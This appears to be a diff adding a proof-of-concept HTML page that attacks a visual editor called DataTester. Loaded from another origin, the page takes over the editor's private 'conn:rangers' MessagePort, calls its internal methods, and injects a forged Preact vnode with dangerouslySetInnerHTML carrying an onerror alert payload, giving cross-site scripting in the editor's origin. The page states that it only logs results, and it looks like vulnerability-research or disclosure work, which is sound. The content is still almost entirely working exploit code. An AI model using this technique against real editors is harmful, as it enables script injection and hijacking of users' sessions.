@@ -1,0 +1,56 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>DataTester conn:rangers port PoC</title>
+<style>body{font:14px monospace;margin:16px}pre{white-space:pre-wrap;border:1px solid #999;padding:8px}</style>
+<h3>PoC: this page is on another origin and was loaded by the visual editor</h3>
+<p>It asks the editor for its private MessagePort, then calls methods on it. Results are shown here only. Nothing is stored or sent anywhere, and no save method is called.</p>
+<pre id="log"></pre>
+<script>
+var L = document.getElementById('log'), port, seq = 0, wait = {};
+function log(a, b) { L.textContent += a + (b === undefined ? '' : ' ' + (typeof b === 'string' ? b : JSON.stringify(b, null, 1))) + '\n'; }
+log('my origin:', location.origin);
+
+function call(scope, name, args, ms) {
+  return new Promise(function (ok) {
+    var id = 'poc-' + (++seq);
+    wait[id] = ok;
+    port.postMessage([0, id, name, args || [], scope]);
+    setTimeout(function () { if (wait[id]) { delete wait[id]; ok({ timeout: true }); } }, ms || 3000);
+  });
+}
+
+// Preact accepts any object whose own "constructor" is undefined as a vnode.
+// postMessage keeps that property (JSON would drop it).
+function vnode(html) {
+  return { type: 'div', props: { dangerouslySetInnerHTML: { __html: html } }, key: null, ref: null, constructor: undefined, __k: null, __: null, __b: 0, __e: null, __d: undefined, __c: null, __v: 990001, __i: -1, __u: 0 };
+}
+
+function onPort(e) {
+  var d = e.data;
+  if (!Array.isArray(d)) return;
+  if (d[0] === 1 && wait[d[1]]) { var f = wait[d[1]]; delete wait[d[1]]; f(d[2] ? { error: d[2].message } : { result: d[3] }); }
+  if (d[0] === 0) { log('editor called me:', [d[2], d[3], d[4]]); port.postMessage([1, d[1], undefined, d[2] === 'getPageKey' ? [{ pageKey: 'poc', actionId: 1 }] : [true]]); }
+}
+
+async function run() {
+  log('getAppInfo ->', await call('tester', 'getAppInfo'));
+  log('control, unknown method ->', await call('tester', 'pocNoSuchMethod'));
+  var alive = false;
+  for (var i = 0; i < 12 && !alive; i++) { var r = await call('editor', 'isMvt', [], 1500); alive = !r.timeout; }
+  log('inspector panel answers on scope "editor":', String(alive));
+  if (!alive) return;
+  log('dispatch ->', await call('editor', 'dispatch', ['setMvtSelectedItem', { currentType: 'section', data: { section_label: vnode('<img src=x onerror=alert(document.domain)>') } }]));
+  log('setTarget ->', await call('editor', 'setTarget', [{ tagName: 'DIV', textContent: '', style: {}, xpath: null }]));
+}
+
+addEventListener('message', function (e) {
+  if (e.data === 'conn:rangers' && e.ports[0] && !port) {
+    port = e.ports[0];
+    log('got conn:rangers port from', e.origin);
+    port.onmessage = onPort;
+    run();
+  }
+});
+var n = 0, t = setInterval(function () { if (port || ++n > 20) return clearInterval(t); parent.postMessage('ab:editor_v2:loaded', '*'); }, 1000);
+</script>
